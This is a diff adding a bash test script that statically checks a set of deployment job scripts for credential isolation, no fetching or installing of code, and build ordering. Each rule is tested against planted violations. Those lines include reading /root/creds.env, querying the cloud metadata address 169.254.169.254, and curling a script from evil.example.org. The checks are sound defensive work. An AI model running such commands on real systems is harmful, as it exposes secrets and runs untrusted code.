@@ -1,0 +1,140 @@
+#!/bin/bash
+# Static checks of the pc1202 s2 job scripts (ernst RV-CREDS-LATE B2). Offline, no box. A stub proves shape, not behaviour: the
+# first real run is the proof. Each rule below is also run against a planted violation and must FAIL there (a check that cannot go red is not one).
+#   bash tests/plugins/pc1202-s2/s2-test.sh [dir]
+set -u
+D=${1:-$(cd "$(dirname "$0")" && pwd)}
+fails=0
+ok() { echo "  ok   $1"; }
+bad() { echo "  FAIL $1" >&2; fails=$((fails + 1)); }
+LIBROOT=$(cd "$D/../../.." && pwd)   # the repo root: the real deploy/wfp/lib.sh and deploy/a-settings.sh the build functions must follow
+lnof() { grep -n "$2" "$1" | grep -v '^[0-9]*:[[:space:]]*#' | sed -n 1p | cut -d: -f1; }
+tokorder() {  # tokorder <file> <function> <a|b|c tokens>: the tokens of the function body in line order, as one line
+  awk -v fn="$2" -v toks="$3" 'BEGIN { n = split(toks, t, "|") } $0 ~ "^" fn "\\(\\)" { on = 1 } on { for (i = 1; i <= n; i++) if (index($0, t[i]) && $0 !~ /^[ \t]*#/) printf "%s;", t[i] } on && /^}/ { on = 0 }' "$1"
+}
+rules() {  # rules <dir> <label>: prints a line per violated rule
+  local d=$1 f
+  for f in prep untrusted job a-prep; do bash -n "$d/pc1202-s2-$f.sh" 2>/dev/null || echo "syntax: $f"; done
+  # the untrusted phase never names a credential, the creds file, a token or the metadata address
+  grep -nE 'creds\.env|CLOUDFLARE_API_TOKEN|PC_LOG_TOKEN|MYSQL_PASSWORD|PC_OP_TOKEN|SPIKE_TOKEN|169\.254|sudo|/root' "$d/pc1202-s2-untrusted.sh" | grep -v '^[0-9]*:#' | sed 's/^/untrusted names a credential or root path: /'
+  # the prep (no creds) never reads creds.env
+  grep -nE 'creds\.env' "$d/pc1202-s2-prep.sh" | grep -v '^[0-9]*:#' | sed 's/^/prep reads the creds: /'
+  # the trusted job fetches nothing: no clone, no package manager, no download of code
+  grep -nE '(^|[ ;(|&])(git clone|git fetch|apt-get|apt |npm (install|ci)|pip |composer |unzip |wget )' "$d/pc1202-s2-job.sh" | grep -v '^[0-9]*:#' | sed 's/^/job fetches or installs: /'
+  grep -nE 'curl[^|]*https?://[^"$ ]*' "$d/pc1202-s2-job.sh" | grep -vE 'api\.cloudflare\.com|\$O_|\$HOSTA|workers\.dev|\$\{?host' | grep -v '^[0-9]*:#' | sed 's/^/job curls an unexpected host: /'
+  # the job never executes anything from pfjob's tree
+  grep -nE '(bash|sh|source|\.|python3( -I)?|node|npm) +["$]?(/home/pfjob|\$HOMEJ)' "$d/pc1202-s2-job.sh" | grep -v '^[0-9]*:#' | sed 's/^/job executes pfjob data: /'
+  # the trusted job reads the creds only after the staged builds were checked, and checks links and paths
+  grep -q 'holds a link or a special file' "$d/pc1202-s2-job.sh" || echo "job: no link check of the staged build"
+  grep -q 'absolute or \.\. path' "$d/pc1202-s2-job.sh" || echo "job: no path check of the staged build"
+  # B4 family: no `cmd | grep -q` anywhere in the three scripts (under pipefail the writer dies on the closed pipe and the check reads 141)
+  for f in prep untrusted job a-prep; do
+    grep -nE '\|[[:space:]]*(e|f)?grep[[:space:]]+(-[A-Za-z]*q|--quiet)' "$d/pc1202-s2-$f.sh" | grep -v '^[0-9]*:[[:space:]]*#' | sed "s/^/$f pipes into grep -q: /"
+  done
+  # the box job has NO database name, credential or port (lead ruling #1649): every database step is in pc1202-s2-a-prep.sh, on the laptop
+  grep -niE 'mysql|3306' "$d/pc1202-s2-job.sh" | grep -v '^[0-9]*:[[:space:]]*#' | sed 's/^/job names a database: /'
+  grep -nE '_ocversions\?op=(install|remove)' "$d/pc1202-s2-job.sh" | grep -v '^[0-9]*:[[:space:]]*#' | sed 's/^/job installs or removes the versions table: /'
+  # kind a has no store import (/_sqlimport answers 409, #1478): the job names it only in comments, and tags every tier A row with the load path
+  grep -nE '_sqlimport' "$d/pc1202-s2-job.sh" | grep -v '^[0-9]*:[[:space:]]*#' | sed 's/^/job uses _sqlimport: /'
+  grep -q 'tag_rows "\$O/rows-\$s.jsonl" "\$A_LOAD_PATH"' "$d/pc1202-s2-job.sh" || echo "job: tier A rows are not tagged with the load path"
+  grep -q '^SITE_A=pc1202a; SITE_B=pc1202b; ADDED=""' "$d/pc1202-s2-job.sh" || echo "job: pc1202a is in the removal list (the lead removes it at item 7)"
+  # placeholders are explicit, and the scripts stop on them
+  grep -q "__PF_SHA__" "$d/pc1202-s2-prep.sh" && grep -q "__PF_SHA__" "$d/pc1202-s2-untrusted.sh" || echo "placeholders: PF_SHA"
+  grep -q 'set -euo pipefail' "$d/pc1202-s2-prep.sh" && grep -q 'set -euo pipefail' "$d/pc1202-s2-untrusted.sh" && grep -q 'set -euo pipefail' "$d/pc1202-s2-job.sh" || echo "a script lacks set -euo pipefail"
+  # the harness runs with a scrubbed environment (no deploy token in the process that talks to plugin pages)
+  grep -q 'env -i ' "$d/pc1202-s2-job.sh" || echo "job: the harness is not run under env -i"
+  # S2-BATCH withdrawn, remote packs (2026-12-03): the b build runs remote_pack_defaults before build.sh (as deploy/wfp/site add does), the a build
+  # a_remote_pack_defaults before its opcache-a.sh; the known-bad fixture goes in BEFORE the packs; the packs are checked after the build; the
+  # trusted job builds nothing; and the two build functions keep the order of deploy/wfp/lib.sh and deploy/a-settings.sh.
+  local u=$d/pc1202-s2-untrusted.sh r1 b1 a1 ao fb fa rb sr
+  r1=$(lnof "$u" '^  remote_pack_defaults$'); b1=$(lnof "$u" '\./build\.sh >')
+  { [ -n "$r1" ] && [ -n "$b1" ] && [ "$r1" -lt "$b1" ]; } || echo "untrusted: remote_pack_defaults is not before the b build"
+  a1=$(lnof "$u" '^  a_remote_pack_defaults$'); ao=$(lnof "$u" '\./opcache-a\.sh >')
+  { [ -n "$a1" ] && [ -n "$ao" ] && [ "$a1" -lt "$ao" ]; } || echo "untrusted: a_remote_pack_defaults is not before the a build"
+  [ "$(grep -c 'add_fixture "\$site" || exit \$?' "$u")" = 2 ] || echo "untrusted: add_fixture is not called once per tier"
+  fb=$(grep -n 'add_fixture "\$site" || exit \$?' "$u" | sed -n 1p | cut -d: -f1); fa=$(grep -n 'add_fixture "\$site" || exit \$?' "$u" | sed -n 2p | cut -d: -f1)
+  rb=$(lnof "$u" 'remote_pack_build "\$woo"'); sr=$(lnof "$u" 'site-remote\.py build/site\.zip')
+  { [ -n "$fb" ] && [ -n "$rb" ] && [ "$fb" -lt "$rb" ]; } || echo "untrusted: the b fixture is not added before the packs"
+  { [ -n "$fa" ] && [ -n "$sr" ] && [ "$fa" -lt "$sr" ]; } || echo "untrusted: the a fixture is not added before the packs"
+  grep -q 'packs_check "\$APP" "\$id"' "$u" || echo "untrusted: the packs are not checked after the build"
+  # pc1202s2c: build/ holds an upstream symlink (build/cache); the tarball is made only after deref_links, and the trusted job still refuses every link
+  [ "$(grep -c '^  deref_links "\$APP/build" || exit \$?$' "$u")" = 1 ] || echo "untrusted: deref_links is not called once before the tarball"
+  rb=$(lnof "$u" '^  deref_links "\$APP/build"'); sr=$(lnof "$u" 'tar -C "\$APP" -czf')
+  { [ -n "$rb" ] && [ -n "$sr" ] && [ "$rb" -lt "$sr" ]; } || echo "untrusted: deref_links does not run before the tarball"
+  grep -nE '(^|[ ;(])(build_dosql|build_a|a_build_primed|\./build\.sh|\./opcache(-a)?\.sh|BUILD=1)' "$d/pc1202-s2-job.sh" | grep -v '^[0-9]*:[[:space:]]*#' | sed 's/^/job builds: /'
+  grep -q 'BUILD=0' "$d/pc1202-s2-job.sh" || echo "job: no BUILD=0 deploy"
+  # B6: the staged id goes to the harness as PC_BUILD_ID on BOTH tiers (one run_harness), the job stops without one, and stage checks the id form
+  grep -q 'PC_BUILD_ID="\$bid"' "$d/pc1202-s2-job.sh" || echo "job: the harness is not given the staged build id (PC_BUILD_ID)"
+  grep -q 'bid=\$(staged_id "\$tier") ||' "$d/pc1202-s2-job.sh" || echo "job: run_harness does not stop without a staged build id"
+  grep -q 'id_form_ok "\$(read_id "\$1")" ||' "$d/pc1202-s2-job.sh" || echo "job: stage does not check the build id form"
+  [ "$(grep -cE '^run_harness "\$SITE_[AB]" ' "$d/pc1202-s2-job.sh")" = 2 ] || echo "job: run_harness is not called once per tier"
+  if [ -f "$LIBROOT/deploy/wfp/lib.sh" ] && [ -f "$LIBROOT/deploy/a-settings.sh" ]; then
+    [ -n "$(tokorder "$LIBROOT/deploy/wfp/lib.sh" build_dosql './prepare.sh|./build.sh >|./opcache.sh >|remote_pack_build "')" ] && [ -n "$(tokorder "$LIBROOT/deploy/a-settings.sh" a_build_primed './opcache-a.sh|a_opcache_count|opcache-remote.py|site-remote.py')" ] || echo "drift: the real functions were not found (a comparison of two empty lists proves nothing)"
+    [ "$(tokorder "$LIBROOT/deploy/wfp/lib.sh" build_dosql './prepare.sh|./build.sh >|./opcache.sh >|remote_pack_build "')" = "$(tokorder "$u" build_b './prepare.sh|./build.sh >|./opcache.sh >|remote_pack_build "')" ] || echo "drift: build_b does not keep the order of build_dosql"
+    [ "$(tokorder "$LIBROOT/deploy/a-settings.sh" a_build_primed './opcache-a.sh|a_opcache_count|opcache-remote.py|site-remote.py')" = "$(tokorder "$u" build_a_pc './opcache-a.sh|a_opcache_count|opcache-remote.py|site-remote.py')" ] || echo "drift: build_a_pc does not keep the order of a_build_primed"
+  fi
+}
+out=$(rules "$D"); [ -z "$out" ] && ok "the s2 job scripts satisfy every rule" || { bad "violations: $out"; }
+# planted violations: each must be reported
+T=$(mktemp -d); trap 'rm -rf "$T"' EXIT
+plant() {  # plant <file> <sed script> <expected text>
+  rm -rf "$T/c"; cp -R "$D" "$T/c"; sed -i.bak "$2" "$T/c/$1"; rm -f "$T/c/$1.bak"
+  if [ "$(cmp -s "$D/$1" "$T/c/$1" && echo same)" = same ]; then bad "planted edit did not load: $3"; return; fi
+  local seen; seen=$(rules "$T/c"); case "$seen" in *"$3"*) ok "planted violation is caught: $3";; *) bad "planted violation NOT caught: $3";; esac
+}
+plant pc1202-s2-untrusted.sh '$a\
+cat /root/creds.env' "untrusted names a credential"
+plant pc1202-s2-untrusted.sh '$a\
+curl -s http://169.254.169.254/' "untrusted names a credential"
+plant pc1202-s2-prep.sh '$a\
+. /root/creds.env' "prep reads the creds"
+plant pc1202-s2-job.sh '$a\
+git clone https://example.org/x.git /tmp/x' "job fetches or installs"
+plant pc1202-s2-job.sh '$a\
+npm install left-pad' "job fetches or installs"
+plant pc1202-s2-job.sh '$a\
+curl -fsS https://evil.example.org/x.sh' "job curls an unexpected host"
+plant pc1202-s2-job.sh '$a\
+bash /home/pfjob/work/x.sh' "job executes pfjob data"
+plant pc1202-s2-job.sh 's/holds a link or a special file/holds nothing/' "no link check"
+plant pc1202-s2-job.sh 's/env -i /env /' "not run under env -i"
+plant pc1202-s2-untrusted.sh '/^  deref_links "$APP\/build" || exit $?$/d' "deref_links is not called once"
+plant pc1202-s2-untrusted.sh 's|^  deref_links "$APP/build" \|\| exit $?$|  : x|;s|^  tar -C "$APP" -czf|  deref_links "$APP/build" \|\| exit $?; tar -C "$APP" -czf|' "deref_links does not run before the tarball"
+plant pc1202-s2-job.sh '$a\
+ls /tmp | grep -q x' "job pipes into grep -q"
+plant pc1202-s2-untrusted.sh '$a\
+ls /tmp | grep -qv x' "untrusted pipes into grep -q"
+plant pc1202-s2-prep.sh '$a\
+ls /tmp | grep -q x' "prep pipes into grep -q"
+plant pc1202-s2-job.sh '$a\
+curl -s "$x/_sqlimport?counts=1"' "job uses _sqlimport"
+plant pc1202-s2-job.sh '$a\
+echo "$MYSQL_HOST"' "job names a database"
+plant pc1202-s2-job.sh '$a\
+mysql -e x' "job names a database"
+plant pc1202-s2-job.sh '$a\
+nc db.example.org 3306' "job names a database"
+plant pc1202-s2-job.sh '$a\
+curl -X POST "$u/_ocversions?op=install"' "job installs or removes"
+plant pc1202-s2-a-prep.sh '$a\
+ls | grep -q x' "a-prep pipes into grep -q"
+plant pc1202-s2-job.sh 's/tag_rows "\$O/tag_rowz "\$O/' "tier A rows are not tagged"
+plant pc1202-s2-job.sh 's/ADDED=""/ADDED="$SITE_A"/' "pc1202a is in the removal list"
+plant pc1202-s2-prep.sh 's/set -euo pipefail/set -u/' "lacks set -euo pipefail"
+plant pc1202-s2-untrusted.sh '/^  remote_pack_defaults$/d' "remote_pack_defaults is not before the b build"
+plant pc1202-s2-untrusted.sh '/^  a_remote_pack_defaults$/d' "a_remote_pack_defaults is not before the a build"
+plant pc1202-s2-untrusted.sh 's|^    blog=$(mktemp); |    : remote_pack_build "$woo"; blog=$(mktemp); |' "the b fixture is not added before the packs"
+plant pc1202-s2-untrusted.sh 's/^    add_fixture "$site" || exit $?$/    : fixture/' "add_fixture is not called once per tier"
+plant pc1202-s2-untrusted.sh 's/packs_check "$APP" "$id"/true "$APP" "$id"/' "the packs are not checked after the build"
+plant pc1202-s2-untrusted.sh 's|\./prepare\.sh \|\| { echo "prepare.sh failed: the loader was not rebuilt"; exit 1; }$|: noprep|' "drift: build_b does not keep the order"
+plant pc1202-s2-job.sh '$a\
+BUILD=1 deploy/wfp/site add x' "job builds"
+plant pc1202-s2-job.sh '$a\
+build_dosql' "job builds"
+plant pc1202-s2-job.sh 's/BUILD=0/BUILD=2/g' "job: no BUILD=0 deploy"
+plant pc1202-s2-job.sh 's/ PC_BUILD_ID="$bid"//' "the harness is not given the staged build id"
+plant pc1202-s2-job.sh 's/bid=$(staged_id "$tier") ||/bid=$(staged_id "$tier"); :/' "run_harness does not stop without a staged build id"
+plant pc1202-s2-job.sh 's/id_form_ok "$(read_id "$1")" ||/true ||/' "stage does not check the build id form"
+plant pc1202-s2-job.sh 's/^run_harness "$SITE_B" b-dosql/: run_harness "$SITE_B" b-dosql/' "run_harness is not called once per tier"
+echo "$fails failing check(s)"
+exit $((fails > 0))
